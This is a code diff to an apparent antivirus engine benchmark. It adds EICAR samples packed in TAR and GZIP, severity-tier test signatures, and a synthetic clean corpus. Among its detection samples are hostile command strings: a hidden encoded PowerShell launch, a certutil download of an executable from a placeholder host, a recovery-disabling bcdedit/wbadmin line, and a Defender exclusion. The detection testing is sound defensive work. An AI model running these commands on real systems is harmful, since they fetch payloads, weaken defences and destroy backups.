@@ -112,6 +112,12 @@ fn main() {
     let mb_per_sec = (stats.bytes_scanned as f64 / 1_048_576.0) / wall;
     println!("throughput_cold files={} bytes={} wall_s={:.3} files_per_sec={:.1} mb_per_sec={:.2} corpus_mb={:.2}",
         stats.files_scanned, stats.bytes_scanned, wall, files_per_sec, mb_per_sec, total_bytes as f64 / 1_048_576.0);
+    if stats.files_scanned > 0 {
+        println!(
+            "per_file_latency_ms cold={:.4}",
+            wall * 1000.0 / stats.files_scanned as f64
+        );
+    }
 
     // Warm-cache second pass (clean files skipped by mtime/size/hash key).
     let mut cache = ScanCache::new();
@@ -231,6 +237,94 @@ fn main() {
         b"Add-MpPreference -ExclusionPath C:\\Temp\\evil",
         "t.ps1",
     );
+    // EICAR inside a TAR (ustar header, data padded to a 512-byte block).
+    let mut tar = Vec::new();
+    let mut hdr = vec![0u8; 512];
+    hdr[..13].copy_from_slice(b"eicar.com.txt");
+    hdr[100..108].copy_from_slice(b"0000644\0");
+    hdr[108..116].copy_from_slice(b"0000000\0");
+    hdr[116..124].copy_from_slice(b"0000000\0");
+    hdr[124..136].copy_from_slice(format!("{:011o}\0", eicar.len()).as_bytes());
+    hdr[136..148].copy_from_slice(b"00000000000\0");
+    for b in &mut hdr[148..156] {
+        *b = b' ';
+    }
+    hdr[156] = b'0';
+    hdr[257..263].copy_from_slice(b"ustar\0");
+    let cksum: u32 = hdr.iter().map(|&b| b as u32).sum();
+    hdr[148..156].copy_from_slice(format!("{:06o}\0 ", cksum).as_bytes());
+    tar.extend_from_slice(&hdr);
+    tar.extend_from_slice(&eicar);
+    tar.resize(1024, 0);
+    check("eicar-in-tar", &tar, "bundle.tar");
+    // EICAR inside a GZIP whose DEFLATE stream uses stored (uncompressed)
+    // blocks — a valid gzip member the engine's inflater must open.
+    let mut gz = vec![0x1f, 0x8b, 8, 0, 0, 0, 0, 0, 0, 255];
+    gz.push(1); // BFINAL=1, BTYPE=00 (stored)
+    gz.extend_from_slice(&(eicar.len() as u16).to_le_bytes());
+    gz.extend_from_slice(&(!(eicar.len() as u16)).to_le_bytes());
+    gz.extend_from_slice(&eicar);
+    gz.extend_from_slice(&novaclean_engine::hash::crc32(&eicar).to_le_bytes());
+    gz.extend_from_slice(&(eicar.len() as u32).to_le_bytes());
+    check("eicar-in-gzip", &gz, "bundle.gz");
+    check(
+        "fileless-encoded-powershell",
+        format!(
+            "powershell -W Hidden -ExecutionPolicy Bypass -EncodedCommand {}",
+            "QUFB".repeat(80)
+        )
+        .as_bytes(),
+        "invoice.ps1",
+    );
+    check(
+        "certutil-download-script",
+        b"certutil -urlcache -f http://198.51.100.23.invalid/p.exe C:\\Temp\\p.exe",
+        "get.bat",
+    );
+    check(
+        "recovery-sabotage-script",
+        b"bcdedit /set {default} recoveryenabled No && wbadmin delete catalog -quiet",
+        "prep.bat",
+    );
+    // ---- Severity-tier corpus (test-only signature DB) --------------------
+    // One synthetic pattern rule per severity tier (low -> critical), each
+    // embedded in an innocent carrier file. Target: zero missed samples.
+    let tier_db_text = "version bench-tiers\n\
+        pattern TIER.LOW low - Test Tier.LowSample hex:4c4f572d544945522d5041594c4f41442d313233\n\
+        pattern TIER.MED medium - Test Tier.MedSample hex:4d45442d544945522d5041594c4f41442d343536\n\
+        pattern TIER.HIGH high - Test Tier.HighSample hex:484947482d544945522d5041594c4f41442d373839\n\
+        pattern TIER.CRIT critical - Test Tier.CritSample hex:435249542d544945522d5041594c4f41442d303132\n";
+    let (tier_db, tier_errs) = SignatureDb::load(tier_db_text);
+    assert!(tier_errs.is_empty(), "tier db errors: {tier_errs:?}");
+    let tier_samples: [(&str, &[u8]); 4] = [
+        ("low", b"LOW-TIER-PAYLOAD-123"),
+        ("medium", b"MED-TIER-PAYLOAD-456"),
+        ("high", b"HIGH-TIER-PAYLOAD-789"),
+        ("critical", b"CRIT-TIER-PAYLOAD-012"),
+    ];
+    let mut tier_total = 0usize;
+    let mut tier_hit = 0usize;
+    for (tier, payload) in tier_samples {
+        tier_total += 1;
+        let mut carrier = b"innocent carrier document, release notes. ".to_vec();
+        carrier.extend_from_slice(payload);
+        let r =
+            novaclean_engine::scanner::scan_bytes_with_db(&carrier, "carrier.txt", &tier_db, today);
+        let hit = r.verdict == Verdict::ConfirmedMalware;
+        if hit {
+            tier_hit += 1;
+        }
+        println!(
+            "tier {} verdict={:?} severity={:?} hit={}",
+            tier, r.verdict, r.severity, hit
+        );
+    }
+    println!(
+        "severity_tiers_detected {}/{} missed={}",
+        tier_hit,
+        tier_total,
+        tier_total - tier_hit
+    );
     println!(
         "offline_detection {}/{} = {:.1}%",
         det_hit,
@@ -267,18 +361,59 @@ fn main() {
             "main.rs",
         ),
     ];
+    // Generated clean corpus (24 more): varied documents, configs, source
+    // files, logs, admin scripts and binary blobs. All synthetic and benign.
+    let mut generated: Vec<(String, Vec<u8>, String)> = Vec::new();
+    for i in 0..6 {
+        generated.push((
+            format!("gen-text-{i}"),
+            format!("Project memo {i}: agenda, minutes, action items. The quick brown fox {i}.")
+                .into_bytes(),
+            format!("memo-{i}.txt"),
+        ));
+        generated.push((
+            format!("gen-json-{i}"),
+            format!(
+                "{{\"service\":\"svc-{i}\",\"port\":{},\"tls\":true}}",
+                8000 + i
+            )
+            .into_bytes(),
+            format!("svc-{i}.json"),
+        ));
+        generated.push((
+            format!("gen-source-{i}"),
+            format!("fn handler_{i}(req: &Request) -> Response {{ Response::ok(\"route {i}\") }}")
+                .into_bytes(),
+            format!("handler-{i}.rs"),
+        ));
+        generated.push((
+            format!("gen-binary-{i}"),
+            prng_bytes(1000 + i as u64, 2048 + i * 512),
+            format!("asset-{i}.bin"),
+        ));
+    }
+    let mut clean_all: Vec<(String, Vec<u8>, String)> = clean_items
+        .iter()
+        .map(|(n, b, f)| (n.to_string(), b.clone(), f.to_string()))
+        .collect();
+    clean_all.extend(generated);
     let mut fp = 0usize;
-    for (name, bytes, fname) in &clean_items {
+    let mut flagged = 0usize;
+    for (name, bytes, fname) in &clean_all {
         let r = scan_bytes(bytes, fname);
         if r.verdict == Verdict::ConfirmedMalware {
             fp += 1;
+        }
+        if r.verdict != Verdict::Clean {
+            flagged += 1;
         }
         println!(
             "clean {} verdict={:?} score={}",
             name, r.verdict, r.heuristic.score
         );
     }
-    println!("false_positives_confirmed {}/{}", fp, clean_items.len());
+    println!("false_positives_confirmed {}/{}", fp, clean_all.len());
+    println!("clean_flagged_nonclean {}/{}", flagged, clean_all.len());
 
     // ---- Ransomware behaviour simulation -----------------------------------
     let mut mon = BehaviourMonitor::new(BehaviourPolicy::default());
